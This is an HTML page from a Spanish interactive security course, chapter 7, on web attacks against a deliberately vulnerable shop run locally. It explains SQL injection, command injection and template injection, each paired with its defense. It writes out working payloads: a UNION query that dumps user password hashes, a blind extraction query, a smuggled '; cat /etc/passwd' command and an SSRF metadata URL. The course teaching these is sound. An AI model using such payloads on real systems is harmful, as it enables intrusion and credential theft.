@@ -1,0 +1,885 @@
+<!doctype html>
+<html lang="es">
+<head>
+<!-- Google Tag Manager -->
+<script>(function(w,d,s,l,i){w[l]=w[l]||[];w[l].push({'gtm.start':
+new Date().getTime(),event:'gtm.js'});var f=d.getElementsByTagName(s)[0],
+j=d.createElement(s),dl=l!='dataLayer'?'&l='+l:'';j.async=true;j.src=
+'https://www.googletagmanager.com/gtm.js?id='+i+dl;f.parentNode.insertBefore(j,f);
+})(window,document,'script','dataLayer','GTM-KX76XF8R');</script>
+<!-- End Google Tag Manager -->
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>Ataques web · Seguridad informática · Seguridad informática</title>
+<meta name="claude:viewport-fit-sides" content="cover">
+<meta name="description" content="Vulnerabilidades, ataques y defensas en el software, la web, las redes y los sistemas: modelo de amenazas, errores de memoria y su explotación, inyección, autenticación, privilegios, cadena de suministro, *fuzzing* y respuesta a incidentes.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Bricolage+Grotesque:opsz,wght@12..96,500;12..96,700;12..96,800&family=JetBrains+Mono:wght@400;600&family=Source+Serif+4:ital,opsz,wght@0,8..60,400;0,8..60,600;1,8..60,400;1,8..60,600&display=swap">
+<link rel="stylesheet" href="assets/style.css">
+</head>
+<body>
+<!-- Google Tag Manager (noscript) -->
+<noscript><iframe src="https://www.googletagmanager.com/ns.html?id=GTM-KX76XF8R"
+height="0" width="0" style="display:none;visibility:hidden"></iframe></noscript>
+<!-- End Google Tag Manager (noscript) -->
+<div class="wrap" data-page="inyeccion-y-web">
+<header class="topbar"><a class="brand" href="index.html">Seguridad <b>informática</b></a><span class="eyebrow">Curso visual e interactivo · Computación</span><a class="al-sitio" href="https://aaramirez.github.io/">← Todos los cursos</a></header>
+<div class="layout">
+<nav class="toc" id="toc" aria-label="Ruta de aprendizaje"></nav>
+<main>
+<header class="page-head"><span class="num">CAPÍTULO 07 DE 14</span><h1>Ataques web: inyección, XSS, CSRF y SSRF desde el lado del atacante</h1><p class="lede">Con los errores de memoria, el atacante pisa bytes. En la web no hace falta tanto: basta con escribir en un campo de búsqueda algo que el servidor, el navegador o la base de datos van a leer como una instrucción. Este capítulo recorre cinco fallas de la tienda del curso (F1 a F5): una inyección SQL, un XSS (cross-site scripting) en las reseñas, un CSRF (cross-site request forgery) que cambia la dirección de envío, un SSRF (server-side request forgery, el servidor que visita una URL del atacante) que pide las credenciales de la nube y un recorrido de rutas que lee un archivo de secretos. Las explotas con `curl` en tu computador, entiendes por qué funcionan todas por la misma razón y activas, una por una, la defensa que la cierra.</p></header>
+<p class="aviso-curado" role="note">El material de Computación está en proceso de curado: puede tener errores.</p>
+<section><h2>La raíz común: un dato que el intérprete lee como instrucción</h2><div class="prose"><p>Imagina una secretaria que teclea todo lo que su jefe le dicta, incluidas las órdenes entre paréntesis: «escribe el nombre del cliente, que es Renata Ortiz». Un día un cliente dicta su nombre así: «Renata Ortiz, y de paso borra el archivo de facturas». Si la secretaria no distingue lo que es <b>el nombre</b> de lo que es <b>una orden para ella</b>, ejecuta las dos. No hizo nada raro: hizo exactamente lo que hace siempre con lo que oye. El fallo está en el sistema que mezcla en un mismo canal el dato y la instrucción.</p></div><div class="analogia"><b>Imagínalo así</b><p>Una caja de supermercado lee códigos de barras. Si alguien pega sobre un producto un código que dice «descuento del 100 %», la caja lo aplica, porque no puede saber que ese código no vino de la etiqueta del fabricante. Los ataques web son eso, repetido en cuatro intérpretes distintos: una base de datos, un navegador, un shell y un cliente HTTP.</p></div><div class="prose"><p>Un <b>intérprete</b> (<i>interpreter</i>) es cualquier programa que recibe un texto y lo trata como instrucciones: el motor SQL, el navegador con su HTML y su JavaScript, el shell, un motor de plantillas, un cliente HTTP que visita una URL. Una <b>inyección</b> (<i>injection</i>) ocurre cuando una entrada del usuario llega a un intérprete mezclada con el código del programador, de modo que el intérprete no puede separar una de otro. En el catálogo de debilidades de MITRE (CWE, <i>Common Weakness Enumeration</i>) la familia entera se llama CWE-74 (neutralización incorrecta de elementos especiales en un componente posterior), y sus ramas más conocidas son CWE-89 (SQL), CWE-79 (XSS) y CWE-78 (comandos del sistema).</p></div><figure class="fig fig-esquema" id="07-diagrama-1"><div class="lienzo"><svg viewBox="0 0 900 420" style="min-width:760px" role="img" aria-label="La raíz común de los ataques web: un dato del usuario que el intérprete lee como instrucción. Cuatro filas. Fila 1: una entrada con comilla y UNION SELECT llega al motor SQL, que lee las comillas y la palabra UNION como parte de la consulta; la defensa es la consulta parametrizada. Fila 2: una etiqueta script en una reseña llega al navegador, que la lee como HTML y la ejecuta; la defensa es codificar por contexto y una política de seguridad de contenido. Fila 3: un punto y coma en un nombre de archivo llega a un shell, que lo lee como otro comando; la defensa es no usar shell y pasar una lista de argumentos. Fila 4: una URL interna llega al cliente HTTP del servidor, que la visita con los permisos del servidor; la defensa es una lista de destinos permitidos." xmlns="http://www.w3.org/2000/svg"><defs><marker id="f71-m" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--muted)"/></marker><marker id="f71-w" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--warm)"/></marker><marker id="f71-g" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--good)"/></marker><marker id="f71-a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--accent)"/></marker></defs>
+<text x="20" y="24" class="t t-xs t-b t-m" text-anchor="start">UN DATO QUE EL INTÉRPRETE LEE COMO INSTRUCCIÓN</text>
+<text x="20" y="52" class="t t-xs t-b" text-anchor="start">LO QUE ESCRIBE EL ATACANTE</text>
+<text x="300" y="52" class="t t-xs t-b" text-anchor="start">EL INTÉRPRETE QUE LO LEE</text>
+<text x="520" y="52" class="t t-xs t-b" text-anchor="start">LO QUE LEE COMO INSTRUCCIÓN</text>
+<text x="730" y="52" class="t t-xs t-b" text-anchor="start">LA DEFENSA</text>
+<rect x="20" y="64" width="250" height="70" rx="6" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="30" y="104" class="t t-s t-mono" text-anchor="start">&#x27; UNION SELECT usuario, hash, 0 …</text>
+<line x1="272" y1="99" x2="296" y2="99" style="stroke:var(--warm);stroke-width:1.8" marker-end="url(#f71-w)"/>
+<rect x="300" y="64" width="190" height="70" rx="6" class="caja"/>
+<text x="395.0" y="84" class="t t-s t-b" text-anchor="middle">Motor SQL (SQLite)</text>
+<line x1="492" y1="99" x2="516" y2="99" style="stroke:var(--warm);stroke-width:1.8" marker-end="url(#f71-w)"/>
+<rect x="520" y="64" width="190" height="70" rx="6" class="caja"/>
+<text x="530" y="104" class="t t-s" text-anchor="start">la comilla y la palabra UNION</text>
+<line x1="712" y1="99" x2="726" y2="99" style="stroke:var(--good);stroke-width:1.8" marker-end="url(#f71-g)"/>
+<rect x="730" y="64" width="160" height="70" rx="6" class="caja" style="fill:var(--good-soft);stroke:var(--good);stroke-width:1.5"/>
+<text x="738" y="94" class="t t-s t-b" text-anchor="start">Consulta</text>
+<text x="738" y="108" class="t t-s t-b" text-anchor="start">parametrizada</text>
+<rect x="20" y="148" width="250" height="70" rx="6" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="30" y="188" class="t t-s t-mono" text-anchor="start">&lt;script&gt;…&lt;/script&gt; en una reseña</text>
+<line x1="272" y1="183" x2="296" y2="183" style="stroke:var(--warm);stroke-width:1.8" marker-end="url(#f71-w)"/>
+<rect x="300" y="148" width="190" height="70" rx="6" class="caja"/>
+<text x="395.0" y="168" class="t t-s t-b" text-anchor="middle">Navegador (HTML)</text>
+<line x1="492" y1="183" x2="516" y2="183" style="stroke:var(--warm);stroke-width:1.8" marker-end="url(#f71-w)"/>
+<rect x="520" y="148" width="190" height="70" rx="6" class="caja"/>
+<text x="530" y="188" class="t t-s" text-anchor="start">la etiqueta y su código</text>
+<line x1="712" y1="183" x2="726" y2="183" style="stroke:var(--good);stroke-width:1.8" marker-end="url(#f71-g)"/>
+<rect x="730" y="148" width="160" height="70" rx="6" class="caja" style="fill:var(--good-soft);stroke:var(--good);stroke-width:1.5"/>
+<text x="738" y="178" class="t t-s t-b" text-anchor="start">Codificar + CSP</text>
+<rect x="20" y="232" width="250" height="70" rx="6" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="30" y="272" class="t t-s t-mono" text-anchor="start">factura.txt; cat /etc/passwd</text>
+<line x1="272" y1="267" x2="296" y2="267" style="stroke:var(--warm);stroke-width:1.8" marker-end="url(#f71-w)"/>
+<rect x="300" y="232" width="190" height="70" rx="6" class="caja"/>
+<text x="395.0" y="252" class="t t-s t-b" text-anchor="middle">Shell del servidor</text>
+<line x1="492" y1="267" x2="516" y2="267" style="stroke:var(--warm);stroke-width:1.8" marker-end="url(#f71-w)"/>
+<rect x="520" y="232" width="190" height="70" rx="6" class="caja"/>
+<text x="530" y="272" class="t t-s" text-anchor="start">el punto y coma</text>
+<line x1="712" y1="267" x2="726" y2="267" style="stroke:var(--good);stroke-width:1.8" marker-end="url(#f71-g)"/>
+<rect x="730" y="232" width="160" height="70" rx="6" class="caja" style="fill:var(--good-soft);stroke:var(--good);stroke-width:1.5"/>
+<text x="738" y="262" class="t t-s t-b" text-anchor="start">Sin shell: lista de</text>
+<text x="738" y="276" class="t t-s t-b" text-anchor="start">argumentos</text>
+<rect x="20" y="316" width="250" height="70" rx="6" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="30" y="356" class="t t-s t-mono" text-anchor="start">http://127.0.0.1:8081/latest/…</text>
+<line x1="272" y1="351" x2="296" y2="351" style="stroke:var(--warm);stroke-width:1.8" marker-end="url(#f71-w)"/>
+<rect x="300" y="316" width="190" height="70" rx="6" class="caja"/>
+<text x="395.0" y="336" class="t t-s t-b" text-anchor="middle">Cliente HTTP del servidor</text>
+<line x1="492" y1="351" x2="516" y2="351" style="stroke:var(--warm);stroke-width:1.8" marker-end="url(#f71-w)"/>
+<rect x="520" y="316" width="190" height="70" rx="6" class="caja"/>
+<text x="530" y="356" class="t t-s" text-anchor="start">la URL y su destino interno</text>
+<line x1="712" y1="351" x2="726" y2="351" style="stroke:var(--good);stroke-width:1.8" marker-end="url(#f71-g)"/>
+<rect x="730" y="316" width="160" height="70" rx="6" class="caja" style="fill:var(--good-soft);stroke:var(--good);stroke-width:1.5"/>
+<text x="738" y="346" class="t t-s t-b" text-anchor="start">Lista de destinos</text>
+<text x="738" y="360" class="t t-s t-b" text-anchor="start">permitidos</text>
+<text x="20" y="405" class="t t-s t-m" text-anchor="start">Cuando el dato y la instrucción viajan en el mismo texto, el intérprete no puede distinguirlos: hay que separarlos antes.</text>
+</svg></div><figcaption><b>Un dato que el intérprete lee como instrucción.</b> Cuatro filas, una por intérprete: lo que escribe el atacante (naranja), el intérprete que lo recibe, lo que este lee como instrucción y la defensa que lo cierra (verde). En las cuatro el patrón es el mismo: el texto del usuario y el del programador viajan juntos y llegan a quien no puede distinguirlos. Las cuatro primeras fallas del capítulo (F1, F2, F4 y F5) son estas filas sobre la tienda del curso.</figcaption></figure><div class="prose"><p>El <b>OWASP Top 10</b>, el listado de riesgos de aplicaciones web de la fundación OWASP, lo refleja. En su edición 2025 la categoría A05 se llama Injection y reúne a la inyección SQL y al XSS (esta última, con más de 30.000 CVE (<i>Common Vulnerabilities and Exposures</i>, identificadores públicos de vulnerabilidades), es la que más registros aporta), mientras que el SSRF y el CSRF quedaron dentro de A01, el control de acceso roto.</p><p>La defensa tiene también una sola idea, y es lo que cierra el capítulo: <b>separar los datos del código antes de que lleguen al intérprete</b> (consultas parametrizadas, codificación según el contexto, listas de lo permitido). Todo lo que sigue es esa idea aplicada a un intérprete distinto.</p><p>Una advertencia de método, igual que en todo el curso. Estas fallas se explotan solo sobre la tienda del curso, sobre aplicaciones hechas para ello (OWASP Juice Shop, DVWA, <i>Damn Vulnerable Web Application</i>) y sobre los retos públicos de PortSwigger. Aquí se explican a nivel de clase de falla y de defensa, sobre una tienda que corre únicamente en tu computador.</p></div></section>
+<section><h2>Inyección SQL: clásica, ciega y por tiempo</h2><div class="prose"><p>La falla F1 vive en el buscador de la tienda, <code>/buscar?q=</code>. El código de <code>tienda_lab.py</code> en modo vulnerable arma la consulta pegando el texto del usuario:</p><div class="code-copia code-lineas"><pre tabindex="0"><code><span class="ln">consultar(f"SELECT sku, nombre, precio FROM productos WHERE nombre LIKE '%{texto}%'")</span></code></pre><button type="button" class="copiar copiar-todo">Copiar</button></div><p>Con <code>Reloj</code> la consulta queda <code>... WHERE nombre LIKE '%Reloj%'</code> y devuelve tres relojes. Con una comilla sola queda <code>... LIKE '%'%'</code>: la primera comilla cierra la cadena que la tienda abrió, el <code>%</code> suelta es un operador, y la última comilla queda abierta. SQLite se queja y la tienda, que en modo vulnerable muestra el mensaje entero, contesta con un error 500 que dice <code>unrecognized token: "'"</code>. Eso confirma al atacante que su entrada llega a la consulta y qué motor hay detrás.</p><p>La <b>inyección SQL clásica</b> (<i>in-band SQL injection</i>, el atacante ve el resultado en la misma respuesta) sigue una receta de tres pasos. Primero, averiguar cuántas columnas tiene la consulta, porque <code>UNION</code> exige que las dos partes tengan las mismas: con <code>' ORDER BY 4 --</code> la base protesta («out of range … between 1 and 3») y con <code>ORDER BY 3</code>, no; son tres. Segundo, unir a la consulta original una propia. Tercero, comentar el resto con <code>--</code> para que la comilla que pone la tienda al final no estorbe. La entrada que sale en la bitácora del incidente del capítulo 12 es esta:</p><div class="code-copia code-lineas"><pre tabindex="0"><code><span class="ln">' UNION SELECT usuario, hash, 0 FROM usuarios --</span></code></pre><button type="button" class="copiar copiar-todo">Copiar</button></div><p>La consulta que recibe la base es <code>SELECT sku, nombre, precio FROM productos WHERE nombre LIKE '%' UNION SELECT usuario, hash, 0 FROM usuarios --%'</code>. Devuelve los diez productos (el patrón <code>%</code> los coincide todos) y, mezcladas, las doce filas de usuarios: <code>admin | 0192023a7bbd73250516f069df18b500</code>, <code>cliente.3001 | e10adc3949ba59abbe56e057f20f883e</code>, y así hasta doce. Son los hashes MD5 de F7: el capítulo 8 los rompe. Fíjate en el detalle que decide si el ataque sirve: sin <code>--</code> al final, la comilla de cierre rompe la consulta; una tautología como <code>zzz' OR '1'='1</code> termina en <code>'1'='1%'</code>, que es falsa, y devuelve cero filas. Los ataques se afinan mirando exactamente cómo queda la consulta armada, y eso es lo que muestra el laboratorio.</p></div><figure class="fig fig-flujo" id="07-diagrama-2"><div class="lienzo"><svg viewBox="0 0 900 520" style="min-width:760px" role="img" aria-label="Inyección SQL en el buscador de la tienda del curso. El atacante envía q igual a comilla, UNION SELECT usuario, hash, 0 FROM usuarios, comentario. El servidor pega la entrada dentro de la consulta SQL. La base ejecuta dos consultas unidas y devuelve los diez productos y las doce filas de usuarios con su hash MD5. La tienda las muestra en la tabla de resultados. Abajo, con una consulta parametrizada, la base recibe la consulta y el dato por separado, busca un nombre que contiene todo el texto y no devuelve nada." xmlns="http://www.w3.org/2000/svg"><defs><marker id="f72-m" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--muted)"/></marker><marker id="f72-w" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--warm)"/></marker><marker id="f72-g" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--good)"/></marker><marker id="f72-a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--accent)"/></marker></defs>
+<text x="20" y="22" class="t t-xs t-b t-m" text-anchor="start">F1 · INYECCIÓN SQL EN /buscar?q=</text>
+<rect x="20" y="40" width="140" height="30" rx="6" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="90.0" y="60" class="t t-s t-b" text-anchor="middle">Atacante</text>
+<line x1="90" y1="74" x2="90" y2="330" class="vida"/>
+<rect x="310" y="40" width="140" height="30" rx="6" class="caja"/>
+<text x="380.0" y="60" class="t t-s t-b" text-anchor="middle">Tienda (servidor)</text>
+<line x1="380" y1="74" x2="380" y2="330" class="vida"/>
+<rect x="630" y="40" width="140" height="30" rx="6" class="caja"/>
+<text x="700.0" y="60" class="t t-s t-b" text-anchor="middle">Base SQLite</text>
+<line x1="700" y1="74" x2="700" y2="330" class="vida"/>
+<circle cx="150" cy="110" r="10" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="150" y="114" class="t t-s t-b" text-anchor="middle">1</text>
+<line x1="92" y1="118" x2="378" y2="118" style="stroke:var(--warm);stroke-width:1.8" marker-end="url(#f72-w)"/>
+<text x="235" y="108" class="t t-s" text-anchor="middle" style="fill:var(--warm)">GET /buscar?q=&#x27; UNION SELECT usuario, hash, 0 FROM usuarios --</text>
+<text x="240" y="134" class="t t-xs t-m" text-anchor="middle">(codificada en la URL: %27%20UNION%20SELECT…)</text>
+<circle cx="420" cy="160" r="10" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="420" y="164" class="t t-s t-b" text-anchor="middle">2</text>
+<line x1="382" y1="175" x2="698" y2="175" style="stroke:var(--warm);stroke-width:1.8" marker-end="url(#f72-w)"/>
+<text x="540" y="166" class="t t-xs t-mono" text-anchor="middle">SELECT sku, nombre, precio FROM productos</text>
+<text x="540" y="190" class="t t-xs t-mono" text-anchor="middle">WHERE nombre LIKE &#x27;%&#x27; UNION SELECT usuario, hash, 0 FROM usuarios --%&#x27;</text>
+<circle cx="420" cy="225" r="10" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="420" y="229" class="t t-s t-b" text-anchor="middle">3</text>
+<line x1="698" y1="240" x2="382" y2="240" style="stroke:var(--muted);stroke-width:1.8" stroke-dasharray="5 4" marker-end="url(#f72-m)"/>
+<text x="540" y="231" class="t t-s" text-anchor="middle">10 productos + 12 filas: admin | 0192023a7bbd…</text>
+<circle cx="150" cy="275" r="10" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="150" y="279" class="t t-s t-b" text-anchor="middle">4</text>
+<line x1="378" y1="290" x2="92" y2="290" style="stroke:var(--warm);stroke-width:1.8" stroke-dasharray="5 4" marker-end="url(#f72-w)"/>
+<text x="235" y="281" class="t t-s" text-anchor="middle" style="fill:var(--warm)">tabla con los 12 hashes MD5</text>
+<text x="20" y="322" class="t t-xs t-m" text-anchor="start">El comentario -- se come el resto de la consulta (%&#x27;): la entrada dejó de ser un dato y es parte de la instrucción.</text>
+<rect x="20" y="345" width="860" height="160" rx="6" class="caja" style="fill:var(--good-soft);stroke:var(--good);stroke-width:1.5"/>
+<text x="34" y="368" class="t t-xs t-b" text-anchor="start" style="fill:var(--good)">LA CORRECCIÓN (modo seguro): la consulta y el dato viajan por separado</text>
+<text x="34" y="392" class="t t-s t-mono" text-anchor="start">consultar(&quot;SELECT sku, nombre, precio FROM productos WHERE nombre LIKE ?&quot;, (f&quot;%{texto}%&quot;,))</text>
+<text x="34" y="418" class="t t-s" text-anchor="start">La base compila primero la consulta, con un hueco (?) donde irá un valor. Después recibe el dato por otro camino.</text>
+<text x="34" y="432" class="t t-s" text-anchor="start">Lo que el atacante escriba, comillas y UNION incluidos, es solo el texto que se busca dentro de un nombre.</text>
+<text x="34" y="446" class="t t-s" text-anchor="start">Resultado en la tienda segura: respuesta 200 y tabla vacía. Con la comilla sola, ya no hay error 500 con el mensaje de SQLite.</text>
+</svg></div><figcaption><b>F1 de punta a punta.</b> (1) El atacante envía <code>q</code> con el <code>UNION</code>. (2) La tienda pega la entrada dentro de la consulta. (3) La base ejecuta las dos partes y devuelve productos y usuarios. (4) La tienda los dibuja en la tabla de resultados. Abajo, la corrección: la consulta parametrizada manda primero la consulta con un hueco y después el dato, por otro camino.</figcaption></figure><div class="lab" id="07-lab-1"><div class="lab-title"><span class="tag">Laboratorio</span><h3>Inyección SQL en el buscador de la tienda: escribe la entrada y mira la consulta armada, su lectura y las filas que devuelve; después cámbiala por una consulta parametrizada</h3></div><p class="hint">Elige un ataque del menú (o escribe el tuyo). En la consulta armada, lo que escribiste va en naranja; debajo se ve cómo lo lee el analizador, ficha por ficha, y qué fichas son tuyas. Con «Los 12 hashes» salen doce filas ajenas; con la comilla sola hay un error 500; con la tautología sin comentario no cambia nada. Pulsa «Consulta parametrizada» y repite cada ataque: ya ninguno hace nada, porque la entrada llegó como un valor y no como parte de la consulta.</p><style>
+[id="07-lab-1"] .c7l1-caja{border:1px solid var(--line);border-radius:10px;background:var(--card);padding:10px 12px;min-width:0}
+[id="07-lab-1"] .c7l1-rot{font:700 .7rem var(--f-display);letter-spacing:.1em;text-transform:uppercase;color:var(--muted);display:block;margin:0 0 6px}
+[id="07-lab-1"] .c7l1-pan{display:grid;grid-template-columns:repeat(auto-fit,minmax(min(100%,330px),1fr));gap:12px;align-items:start}
+[id="07-lab-1"] .c7l1-q{font:500 .84rem var(--f-mono);line-height:1.7;overflow-wrap:anywhere;margin:0}
+[id="07-lab-1"] .c7l1-q .u{background:var(--warm-soft);color:var(--warm);border-radius:3px;padding:0 1px;font-weight:700}
+[id="07-lab-1"] .c7l1-q .p{background:var(--accent-soft);color:var(--accent);border-radius:3px;padding:0 1px;font-weight:700}
+[id="07-lab-1"] .c7l1-toks{display:flex;flex-wrap:wrap;gap:4px;margin:0;padding:0;list-style:none}
+[id="07-lab-1"] .c7l1-toks li{font:500 .74rem var(--f-mono);border:1px solid var(--line);border-radius:5px;padding:1px 6px;background:var(--paper);color:var(--ink)}
+[id="07-lab-1"] .c7l1-toks li small{display:block;font:600 .6rem var(--f-display);letter-spacing:.06em;text-transform:uppercase;color:var(--muted)}
+[id="07-lab-1"] .c7l1-toks li.u{border-color:var(--warm);background:var(--warm-soft)}
+[id="07-lab-1"] .c7l1-toks li.err{border-color:var(--warm);border-style:dashed}
+[id="07-lab-1"] .c7l1-tbl{width:100%;font:500 .78rem var(--f-mono);border-collapse:collapse}
+[id="07-lab-1"] .c7l1-tbl th,[id="07-lab-1"] .c7l1-tbl td{padding:2px 6px;border-bottom:1px solid var(--line);text-align:left;overflow-wrap:anywhere;vertical-align:top}
+[id="07-lab-1"] .c7l1-tbl tr.s td{background:var(--warm-soft);color:var(--ink)}
+[id="07-lab-1"] .c7l1-err{font:500 .82rem var(--f-mono);color:var(--warm);margin:0;overflow-wrap:anywhere}
+[id="07-lab-1"] .c7l1-in{width:100%;font:500 .9rem var(--f-mono);padding:6px 8px;border:1px solid var(--line);border-radius:6px;background:var(--card);color:var(--ink);box-sizing:border-box}
+</style>
+<div class="opciones">
+  <label>Ataque de ejemplo
+    <select id="c7l1-pre"></select>
+  </label>
+  <label>Lo que escribes en el buscador (<code>q</code>)
+    <input type="text" id="c7l1-q" class="c7l1-in" value="Reloj" spellcheck="false" autocomplete="off">
+  </label>
+</div>
+<div class="btns" role="group" aria-label="Modo de la tienda">
+  <button type="button" class="primary" id="c7l1-vul" aria-pressed="true">Consulta armada con texto (vulnerable)</button>
+  <button type="button" id="c7l1-par" aria-pressed="false">Consulta parametrizada (segura)</button>
+  <button type="button" id="c7l1-rs">Reiniciar</button>
+</div>
+<div class="c7l1-pan">
+  <div class="c7l1-caja"><span class="c7l1-rot">La consulta que recibe la base</span><p class="c7l1-q" id="c7l1-sql"></p></div>
+  <div class="c7l1-caja"><span class="c7l1-rot">Cómo la lee el analizador (en naranja, lo que puso el atacante)</span><ul class="c7l1-toks" id="c7l1-toks"></ul></div>
+</div>
+<div class="c7l1-caja" style="margin-top:12px"><span class="c7l1-rot">Lo que devuelve la base (la página la muestra en una tabla)</span><div id="c7l1-res"></div></div>
+<div class="readout texto" id="c7l1-out" aria-live="polite"><span>Cargando…</span></div>
+<p class="hint">Simulación en la página: no hay servidor ni base real, pero imita lo que responde <code>tienda_lab.py</code> (tres columnas, SQLite). Lo que escribes nunca se ejecuta: se dibuja como texto. Los casos de ejemplo son los de la práctica con <code>curl</code>.</p></div><div class="prose"><p>Cuando la página no muestra ni filas ajenas ni errores, la inyección no desaparece: se vuelve <b>ciega</b> (<i>blind</i>). El atacante hace preguntas de sí o no y mira si la respuesta cambia. Con <code>Reloj%' AND (SELECT substr(hash,1,1) FROM usuarios WHERE usuario='admin')='0' --</code> la tabla muestra tres relojes (el primer carácter del hash de <code>admin</code> es <code>0</code>); con <code>='9'</code> no muestra ninguno. Repitiendo posición por posición, 32 caracteres con hasta 16 opciones cada uno, el atacante reconstruye el hash sin que la página muestre nunca la tabla <code>usuarios</code>. Es lento y lo hace <code>sqlmap</code>, prueba de que esconder los mensajes de error no es una defensa. La variante <b>por tiempo</b> (<i>time-based</i>) hace la pregunta con una consulta que tarda más si la respuesta es sí, y mide la demora; SQLite no trae una función de espera, pero PostgreSQL tiene <code>pg_sleep</code> y MySQL tiene <code>SLEEP</code>, y por eso este tipo se estudia en los retos de PortSwigger y no en esta tienda.</p><p>La defensa que cierra la clase entera es la <b>consulta parametrizada</b> (<i>parameterized query</i> o <i>prepared statement</i>): la base recibe primero la consulta con un hueco (<code>?</code>) y después el valor, por un camino separado. Lo que hace <code>tienda_lab.py --segura</code>:</p><div class="code-copia code-lineas"><pre tabindex="0"><code><span class="ln">consultar("SELECT sku, nombre, precio FROM productos WHERE nombre LIKE ?", (f"%{texto}%",))</span></code></pre><button type="button" class="copiar copiar-todo">Copiar</button></div><p>No se trata de «escapar bien las comillas»: se trata de que nunca exista una consulta armada con texto. Las defensas complementarias valen, pero no sustituyen: una cuenta de base con el mínimo privilegio (que la tienda no pueda leer <code>usuarios</code> desde el buscador), mensajes de error genéricos y un filtrado de formato donde el dato tiene forma conocida. La lista completa está en la <a href="https://cheatsheetseries.owasp.org/cheatsheets/SQL_Injection_Prevention_Cheat_Sheet.html" target="_blank" rel="noopener">hoja de la OWASP sobre prevención</a>. Para escribir SQL desde cero, el <a href="https://aaramirez.github.io/bases-de-datos/03-consultas-sql.html" target="_blank" rel="noopener">curso de Bases de datos</a> lo explica.</p></div></section>
+<section><h2>Inyección de comandos y de plantillas en el servidor</h2><div class="prose"><p>La misma raíz, en otros dos intérpretes del lado del servidor. Imagina que la tienda quisiera comprimir una factura antes de enviarla:</p><div class="code-copia code-lineas"><pre tabindex="0"><code><span class="ln">subprocess.run(f"tar -czf envio.tgz {nombre}", shell=True)</span></code></pre><button type="button" class="copiar copiar-todo">Copiar</button></div><p>Con <code>shell=True</code> el texto completo lo lee un shell, y para el shell un <code>;</code>, un <code>|</code> o un <code>$(…)</code> dentro de <code>nombre</code> empiezan otro comando. Es la <b>inyección de comandos</b> (<i>OS command injection</i>, CWE-78): el dato <code>factura-59521.txt; cat /etc/passwd</code> se vuelve dos comandos. La corrección es la misma idea de la consulta parametrizada: <b>no hay shell, hay una lista de argumentos</b>.</p><div class="code-copia code-lineas"><pre tabindex="0"><code><span class="ln">subprocess.run(["tar", "-czf", "envio.tgz", nombre], shell=False)</span></code></pre><button type="button" class="copiar copiar-todo">Copiar</button></div><p>Ahora <code>nombre</code> es un argumento entero, con punto y coma incluido. Si aun así <code>nombre</code> empieza por <code>-</code>, <code>tar</code> lo leerá como una opción: por eso se valida la forma del dato (aquí, <code>factura-NNNNN.txt</code>) y se antepone <code>--</code> para terminar las opciones. La tienda del curso no tiene esta falla; el patrón se estudia en los <a href="https://portswigger.net/web-security/os-command-injection/lab-simple" target="_blank" rel="noopener">retos de comandos de PortSwigger</a>.</p><p>La <b>inyección de plantillas del lado del servidor</b> (<i>server-side template injection</i>, SSTI, CWE-1336) ocurre cuando el programador no pasa la entrada como una variable de la plantilla sino que la concatena dentro de su texto: <code>render_template_string("Hola " + nombre)</code> en Flask. El motor (Jinja2, en ese caso) lee <code>{{ 7*7 }}</code> como una expresión y responde <code>49</code>; esa respuesta es la sonda con la que se detecta la falla, y desde la expresión se llega a los objetos del lenguaje y, en los motores sin protección, a ejecutar código. James Kettle, de PortSwigger, la popularizó con su <a href="https://portswigger.net/research/server-side-template-injection" target="_blank" rel="noopener">investigación de 2015</a>. La defensa: la entrada va como <b>dato</b> al renderizar (<code>render_template("saludo.html", nombre=nombre)</code>), nunca dentro del texto de la plantilla.</p></div></section>
